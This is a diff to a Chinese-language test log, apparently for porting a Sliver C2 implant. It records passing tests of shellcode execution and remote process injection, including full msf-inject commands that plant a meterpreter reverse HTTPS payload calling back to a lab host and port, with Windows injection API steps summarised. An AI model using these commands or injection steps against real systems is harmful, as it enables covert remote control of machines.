@@ -3405,9 +3405,9 @@ wasm ls
 |---|---|---|
 | `execute-shellcode <file>`（Pid=0，本地执行） | **PASS**（INTEGRAL_STRAP @8da913e4） | **PASS**（CHILLY_READ @8da913e4，`/tmp/sliver_task_ok`=`ok`） |
 | `execute-shellcode -r <file>`（RWX 页） | **PASS** | 未单测（`rwx_pages` 在 POSIX 被忽略、统一 `mprotect` RX，与 Go 一致） |
-| `execute-shellcode --pid <pid> <file>` | **PASS**（注入 notepad PID 4292，输出 `Executed shellcode on target`） | 待测（S2：应 no-op 成功） |
+| `execute-shellcode --pid <pid> <file>` | **PASS**（注入 notepad PID 4292，输出 `Executed shellcode on target`） | **PASS**（`--pid 1` 返回 `Executed shellcode on target`，no-op 对齐 Go） |
 | `msf --payload … --lhost … --lport …`（Pid=0） | **PASS**（Task 成功；控制台显示 `Failed to inject payload:` 空错误，见 57.3） | **PASS**（同左） |
-| `msf-inject --pid <pid> …` | 待测（S1：上次缺 `--lhost`，client 直接报 `Invalid lhost ''`） | 待测（S3：应 no-op 成功） |
+| `msf-inject --pid <pid> …` | **PASS**（`--pid 5048`，两次执行；第二次 VM 弹出新 notepad 窗口 = 可见注入成功） | **PASS**（`--pid 1` no-op 成功） |
 
 已通过的原始输出（2026-12-19）：
 
@@ -3489,3 +3489,16 @@ $env:PATH = "D:\GOPATH\src\C2\sliver\output\msfshim;" + $env:PATH
 - `TaskReq.Pid == 0` → `sliver_local_shellcode()`：Windows `VirtualAlloc`(RW/RWX)→拷贝→非 rwx 改 RX→`CreateThread`；POSIX `mmap`→`mprotect` RX→`fork` 子进程（关 fd≥3）→调用→`_exit(0)`，父 `waitpid`，信号/非零退出=失败。
 - `Pid != 0`：Windows 远程注入（原有 OpenProcess/VirtualAllocEx/WriteProcessMemory/(VirtualProtectEx)/CreateRemoteThread）；POSIX `sliver_inject_shellcode` 改为返回 0 no-op（对齐 Go Linux/Darwin `RemoteTask return nil`）。
 - 单测 `tests/unit/test_local_shellcode.c`（ret 成功、ud2 失败）；WSL gate-ON ctest 19 项 / 18 通过（旧 `config_self_check`）；MinGW/MSVC gate-ON/OFF 构建通过。
+
+### 57.6 最终验收记录（2026-12-19 12:22，双平台 **PASS**）
+
+- **Windows `INTEGRAL_STRAP`（@8da913e4）**：
+  `execute-shellcode shellcode-ret.bin` → `Executed shellcode on target`；`-r` 同；`execute-shellcode --pid 4292 w64_notepad.bin` → 成功；
+  `msf --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444` → `[!] Failed to inject payload:`（空，成功）；
+  `msf-inject --pid 5048 --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444` 执行两次 → 控制台 `[!] Failed to inject payload:`（空，成功），**第二次 VM 弹出新 notepad 窗口**（目标进程里执行了 shellcode，可见效果）。
+- **Linux `CHILLY_READ`（@8da913e4）**：
+  `execute-shellcode shellcode-linux-x64-writefile.bin` → 成功，`/tmp/sliver_task_ok`=`ok`；
+  `execute-shellcode --pid 1 shellcode-ret.bin` → `Executed shellcode on target`（no-op，`/tmp/sliver_task_ok` 仍为 `ok`）；
+  `msf-inject --pid 1 --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444` → `[!] Failed to inject payload:`（空，no-op 成功）；
+  `msf --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444` → 同（成功）。
+- 结论：`execute-shellcode` / `msf` / `msf-inject` 双平台**验收 PASS**；`104 §57` 整节收口；`97 #104`、`114` 同步更新。
